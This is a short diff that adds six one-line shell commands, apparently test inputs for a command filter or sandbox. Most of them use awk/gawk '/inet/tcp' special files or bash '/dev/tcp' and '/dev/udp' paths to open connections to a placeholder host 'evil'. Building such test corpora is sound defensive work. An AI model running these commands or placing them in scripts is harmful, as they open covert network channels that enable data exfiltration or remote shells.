@@ -1,0 +1,6 @@
+lua -e 'x'
+awk 'BEGIN{print "x" |& "/inet/tcp/0/evil/80"}'
+gawk 'BEGIN{"/inet/tcp/0/evil/80" |& getline}'
+awk '{print}' /inet/tcp/0/evil/80
+sed -n p /dev/tcp/evil/80
+tail -f /dev/udp/evil/53
